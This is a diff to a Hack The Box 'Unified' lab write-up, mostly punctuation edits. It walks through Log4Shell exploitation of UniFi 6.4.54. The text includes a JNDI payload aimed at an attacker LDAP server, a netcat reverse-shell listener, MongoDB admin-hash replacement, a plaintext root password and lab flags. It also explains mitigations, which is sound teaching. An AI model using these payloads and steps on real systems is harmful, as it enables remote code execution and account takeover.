@@ -1,4 +1,4 @@
-# HTB — Unified
+# HTB: Unified
 
 ```
  ██╗   ██╗███╗   ██╗██╗███████╗██╗███████╗██████╗ 
@@ -34,8 +34,8 @@
 
 ## Progress Checklist
 
-- [x] Port scan — 22 (SSH), 6789, 8080, 8443, 8843, 8880 (UniFi Network Application)
-- [x] Identified UniFi 6.4.54 on HTTPS — confirmed CVE-2021-44228 (Log4Shell) attack surface
+- [x] Port scan: 22 (SSH), 6789, 8080, 8443, 8843, 8880 (UniFi Network Application)
+- [x] Identified UniFi 6.4.54 on HTTPS: confirmed CVE-2021-44228 (Log4Shell) attack surface
 - [x] Cloned Log4jUnifi, built rogue-jndi submodule, installed Python requirements
 - [x] `python exploit.py` injected JNDI payload into login `username`/`remember` fields
 - [x] Reverse shell caught as `unifi` via `nc -lvnp 4444`
@@ -69,15 +69,15 @@
 
 ## TL;DR
 
-UniFi Network Application 6.4.54 running on port 8443 is vulnerable to Log4Shell (CVE-2021-44228). The login endpoint logs the `username` and `remember` POST parameters without sanitization, so injecting `${jndi:ldap://attacker:1389/o=tomcat}` into both fields triggers a JNDI lookup that fetches and executes a malicious payload from a rogue LDAP server. Shell lands as `unifi`. MongoDB is exposed locally on port 27117 with no authentication — connect, find the administrator's user document, replace the `x_shadow` field with a freshly-generated SHA-512 hash for a known password, then log into the UniFi web panel as `administrator`. The Site settings page exposes plaintext SSH root credentials. SSH in as root.
+UniFi Network Application 6.4.54 running on port 8443 is vulnerable to Log4Shell (CVE-2021-44228). The login endpoint logs the `username` and `remember` POST parameters without sanitization, so injecting `${jndi:ldap://attacker:1389/o=tomcat}` into both fields triggers a JNDI lookup that fetches and executes a malicious payload from a rogue LDAP server. Shell lands as `unifi`. MongoDB is exposed locally on port 27117 with no authentication: connect, find the administrator's user document, replace the `x_shadow` field with a freshly-generated SHA-512 hash for a known password, then log into the UniFi web panel as `administrator`. The Site settings page exposes plaintext SSH root credentials. SSH in as root.
 
 ---
 
 ## Introduction
 
-Unified is a HTB Starting Point box built around one of the most impactful vulnerabilities of the last decade: Log4Shell (CVE-2021-44228). UniFi's Network Application runs on Java and logs user-supplied input through Log4j2 — which means anything the login endpoint logs is potentially a code execution vector. The JNDI lookup string `${jndi:ldap://...}` gets interpreted by Log4j before it hits any application logic, which is the kind of design decision that haunts you at 2 AM when the CVE drops.
+Unified is a HTB Starting Point box built around one of the most impactful vulnerabilities of the last decade: Log4Shell (CVE-2021-44228). UniFi's Network Application runs on Java and logs user-supplied input through Log4j2, which means anything the login endpoint logs is potentially a code execution vector. The JNDI lookup string `${jndi:ldap://...}` gets interpreted by Log4j before it hits any application logic, which is the kind of design decision that haunts you at 2 AM when the CVE drops.
 
-The escalation from `unifi` to `root` doesn't require any CVE — just the observation that the application's MongoDB backend is running locally with no authentication and stores admin credentials as replaceable SHA-512 hashes. Swap the hash, log in through the web UI, navigate to Site settings, and the box hands you the root SSH password in plaintext. It's almost polite.
+The escalation from `unifi` to `root` doesn't require any CVE, just the observation that the application's MongoDB backend is running locally with no authentication and stores admin credentials as replaceable SHA-512 hashes. Swap the hash, log in through the web UI, navigate to Site settings, and the box hands you the root SSH password in plaintext. It's almost polite.
 
 ---
 
@@ -95,20 +95,20 @@ Six open ports:
 |---|---|---|
 | 22/tcp | SSH | OpenSSH 8.2p1 Ubuntu |
 | 6789/tcp | ibm-db2-admin? | UniFi inform port (device communication) |
-| 8080/tcp | HTTP | Apache Tomcat — redirects to `/manage` |
-| 8443/tcp | HTTPS | UniFi web interface — `commonName=UniFi`, Ubiquiti Inc. certificate |
+| 8080/tcp | HTTP | Apache Tomcat, redirects to `/manage` |
+| 8443/tcp | HTTPS | UniFi web interface, `commonName=UniFi`, Ubiquiti Inc. certificate |
 | 8843/tcp | HTTPS | UniFi guest portal |
 | 8880/tcp | HTTP | UniFi HTTP portal redirect |
 
-The TLS certificate on 8443 is immediately revealing: `commonName=UniFi`, `organizationName=Ubiquiti Inc.` — this is the Ubiquiti UniFi Network Application. The certificate expired in April 2024, which is decorative at this point.
+The TLS certificate on 8443 is immediately revealing: `commonName=UniFi`, `organizationName=Ubiquiti Inc.`: this is the Ubiquiti UniFi Network Application. The certificate expired in April 2024, which is decorative at this point.
 
 Browsing to `https://10.129.35.160:8443/manage/account/login?redirect=%2Fmanage` confirmed the login portal.
 
 ### Vulnerability Research
 
-UniFi Network Application is a Java-based controller. The login endpoint processes user input through Log4j2 for logging purposes. CVE-2021-44228 (Log4Shell) affects Log4j2 versions 2.0-beta9 through 2.15.0 — any input that ends up in a log message can be processed as a lookup expression, and `${jndi:ldap://attacker/payload}` triggers an outbound LDAP connection that fetches and executes attacker-controlled Java code.
+UniFi Network Application is a Java-based controller. The login endpoint processes user input through Log4j2 for logging purposes. CVE-2021-44228 (Log4Shell) affects Log4j2 versions 2.0-beta9 through 2.15.0: any input that ends up in a log message can be processed as a lookup expression, and `${jndi:ldap://attacker/payload}` triggers an outbound LDAP connection that fetches and executes attacker-controlled Java code.
 
-UniFi 6.4.54 is within the vulnerable range. The `username` and `remember` POST fields in the login request are both logged — confirmed attack surface.
+UniFi 6.4.54 is within the vulnerable range. The `username` and `remember` POST fields in the login request are both logged: confirmed attack surface.
 
 ---
 
@@ -157,7 +157,7 @@ Started a listener on the attack box:
 nc -lvnp 4444
 ```
 
-Fired the exploit — the JNDI string goes into both the `username` and `remember` fields of the login JSON body:
+Fired the exploit: the JNDI string goes into both the `username` and `remember` fields of the login JSON body:
 
 ```bash
 python exploit.py -u https://10.129.35.160:8443 -i 10.10.14.92 -p 4444
@@ -207,7 +207,7 @@ cat /home/michael/user.txt
 6ced1a6a89e666c0620cdb10262ba127
 ```
 
-*(First attempt typo: `/home/michiael/` — the box does not share your typos' sense of humor.)*
+*(First attempt typo: `/home/michiael/`; the box does not share your typos' sense of humor.)*
 
 ### MongoDB Discovery
 
@@ -222,13 +222,13 @@ unifi  67  ... bin/mongod --dbpath /usr/lib/unifi/data/db --port 27117
                --bind_ip 127.0.0.1
 ```
 
-MongoDB running locally on port **27117**, bound to loopback only. No `--auth` flag in the process arguments — unauthenticated access.
+MongoDB running locally on port **27117**, bound to loopback only. No `--auth` flag in the process arguments: unauthenticated access.
 
 ---
 
 ## Exploitation
 
-### MongoDB — Credential Manipulation
+### MongoDB: Credential Manipulation
 
 Connect to the `ace` database (UniFi's default):
 
@@ -299,7 +299,7 @@ e50bc93c75b634e4b272d2f771c33681
 
 ## Rabbit Holes
 
-**JNDI-Exploit-Kit:** The first tool tried. Cloned the repo, confirmed the JAR was there, ran it against the target — no callback. The tool's gadget chains depend on specific classpath libraries that UniFi's environment didn't have in the right versions, and Java 27's module restrictions blocked the TemplatesImpl payload path. Wasted about 15 minutes before switching to the UniFi-specific tool.
+**JNDI-Exploit-Kit:** The first tool tried. Cloned the repo, confirmed the JAR was there, ran it against the target. No callback. The tool's gadget chains depend on specific classpath libraries that UniFi's environment didn't have in the right versions, and Java 27's module restrictions blocked the TemplatesImpl payload path. Wasted about 15 minutes before switching to the UniFi-specific tool.
 
 **`ss` and `netstat` not in PATH:** After landing the shell and trying to enumerate listening ports, `ss` and `netstat` both returned `command not found`. These tools exist on the box but aren't in the `unifi` user's PATH. `ps aux | grep mongo` is always a reliable fallback for finding running database services when network enumeration tools aren't accessible.
 
@@ -320,19 +320,19 @@ e50bc93c75b634e4b272d2f771c33681
 
 ## Mitigations
 
-**Log4Shell (CVE-2021-44228) — Upgrade Log4j2:** The root cause is Log4j2 versions below 2.16.0 processing JNDI lookup expressions from user-controlled input. The fix is to upgrade to Log4j2 ≥ 2.16.0, which removed message lookup substitution entirely. As a temporary mitigation for older versions, setting `log4j2.formatMsgNoLookups=true` or removing the `JndiLookup` class from the classpath disables the vulnerable feature. UniFi Network Application ≥ 6.5.54 addressed this.
+**Log4Shell (CVE-2021-44228): Upgrade Log4j2:** The root cause is Log4j2 versions below 2.16.0 processing JNDI lookup expressions from user-controlled input. The fix is to upgrade to Log4j2 ≥ 2.16.0, which removed message lookup substitution entirely. As a temporary mitigation for older versions, setting `log4j2.formatMsgNoLookups=true` or removing the `JndiLookup` class from the classpath disables the vulnerable feature. UniFi Network Application ≥ 6.5.54 addressed this.
 
 **Unauthenticated MongoDB:** The MongoDB instance ran on `127.0.0.1:27117` with no `--auth` flag, allowing any local user (including the `unifi` service account from the shell) to connect and modify any collection. MongoDB should be started with `--auth` enabled, and the UniFi application user should be granted only the minimum necessary database permissions (read/write to `ace`, not the ability to modify admin credentials).
 
 **Plaintext SSH Credentials in Web UI:** The Site settings page exposed `root:NotACrackablePassword4U2022` in plaintext. SSH credentials for managed infrastructure should never be stored in plaintext in an application's web interface. Ubiquiti should use SSH key-based authentication for device management rather than storing passwords that any administrator-level web user can read.
 
-**SHA-512 Without Salt Control:** The `x_shadow` field stored SHA-512 hashes, but the hash replacement attack worked because the database was writable without authentication and the hash could be substituted wholesale. Defense-in-depth would include database authentication (see above) and application-level integrity checks on credential fields, but the real fix is the MongoDB auth issue — without database write access, the hash replacement is impossible.
+**SHA-512 Without Salt Control:** The `x_shadow` field stored SHA-512 hashes, but the hash replacement attack worked because the database was writable without authentication and the hash could be substituted wholesale. Defense-in-depth would include database authentication (see above) and application-level integrity checks on credential fields, but the real fix is the MongoDB auth issue: without database write access, the hash replacement is impossible.
 
 ---
 
 ## Key Takeaway
 
-Log4Shell is the cleanest example of why logging user-controlled input without sanitization is dangerous: the exploit isn't in the application logic, it's in the logging framework processing the data before the application even sees it. The JNDI lookup fires at the log statement — the rest of the application's input validation, authentication checks, and business logic all happen after the RCE has already occurred. There's no patch to the application that fixes this; it requires upgrading the library.
+Log4Shell is the cleanest example of why logging user-controlled input without sanitization is dangerous: the exploit isn't in the application logic, it's in the logging framework processing the data before the application even sees it. The JNDI lookup fires at the log statement. The rest of the application's input validation, authentication checks, and business logic all happen after the RCE has already occurred. There's no patch to the application that fixes this; it requires upgrading the library.
 
 The escalation path reinforces the principle of least privilege for service accounts. The `unifi` OS user could connect to MongoDB and rewrite admin credentials because MongoDB had no authentication requirement. A properly configured environment would have MongoDB require authentication, the UniFi service account would have only the permissions it needs for application operation, and the SSH root credentials would never be stored in a plaintext-readable field in the application's web UI. Any one of those three controls breaks the escalation chain.
 
@@ -342,7 +342,7 @@ The escalation path reinforces the principle of least privilege for service acco
 
 I'd skip JNDI-Exploit-Kit entirely and go straight to Log4jUnifi. When the target is a specific known-vulnerable application (UniFi), a tool built for that application beats a generic one. The generic tool's gadget chains are a compatibility gamble; the specialized tool handles the environment specifics for you.
 
-For the MongoDB step — `ps aux | grep mongo` or `ps aux | grep 27` to find the port before even trying `ss` or `netstat`. Service processes listed in `ps` give you port numbers directly from their command-line arguments, and `ps` is almost always in PATH even when network tools aren't.
+For the MongoDB step, `ps aux | grep mongo` or `ps aux | grep 27` to find the port before even trying `ss` or `netstat`. Service processes listed in `ps` give you port numbers directly from their command-line arguments, and `ps` is almost always in PATH even when network tools aren't.
 
 The typo on the username path (`michiael` vs `michael`) is embarrassing in retrospect. `ls /home` takes two seconds and should always be the first step before guessing home directory names. Lesson noted, probably not learned permanently.
 
